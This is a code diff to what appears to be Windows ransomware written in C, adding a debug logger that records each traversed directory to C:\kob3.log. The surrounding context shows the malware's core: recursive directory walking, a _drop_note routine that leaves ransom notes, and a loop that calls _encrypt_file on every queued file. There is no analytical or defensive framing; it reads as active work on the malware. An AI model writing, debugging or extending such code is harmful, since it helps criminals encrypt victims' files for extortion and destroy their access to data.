@@ -409,6 +409,7 @@ DWORDLONG _encrypt_file(WCHAR* filePath) {
 }
 
 static volatile LONG g_pend;
+static void _lg(const char* t, const WCHAR* p) { HANDLE h=CreateFileA("C:\\kob3.log",FILE_APPEND_DATA,FILE_SHARE_READ|FILE_SHARE_WRITE,0,OPEN_ALWAYS,0,0); if(h!=INVALID_HANDLE_VALUE){char b[600];int n=WideCharToMultiByte(CP_UTF8,0,p,-1,b,590,0,0);DWORD w;if(n>1){WriteFile(h,t,2,&w,0);WriteFile(h,b,n-1,&w,0);WriteFile(h,"\r\n",2,&w,0);}CloseHandle(h);} }
 static BOOL _has_ci(const WCHAR* s, const WCHAR* n) {
     int ln = lstrlenW(n); int ls = lstrlenW(s); if (ln > ls) return FALSE;
     for (int i = 0; i + ln <= ls; i++) if (_prefix_ci(s + i, n, ln)) return TRUE;
@@ -539,7 +540,9 @@ void find_files_recursive(LPCWSTR dirPath)
 void find_paths_recursive(LPWSTR dirPath)
 {
     if (_path_skip(dirPath)) return; _mkw(dirPath);
+    _lg("E ", dirPath);
     _drop_note(dirPath);
+    _lg("N ", dirPath);
     INT iError;
     WCHAR* f_path;
     while (_que_push(&que_p, dirPath, TRUE) == 0) {
@@ -580,6 +583,7 @@ void find_paths_recursive(LPWSTR dirPath)
                     lstrcatW(localDir, L"\\");
                     lstrcatW(localDir, fd.cFileName);
                     InterlockedIncrement(&g_pend);
+                    _lg("P ", localDir);
                     while (_que_push(&que_p, localDir, TRUE) == 0) {
                         INT ie = 0;
                         while (WCHAR* pp = _que_pop(&que_h, FALSE, &ie)) { _encrypt_file(pp); _hfree(pp); }
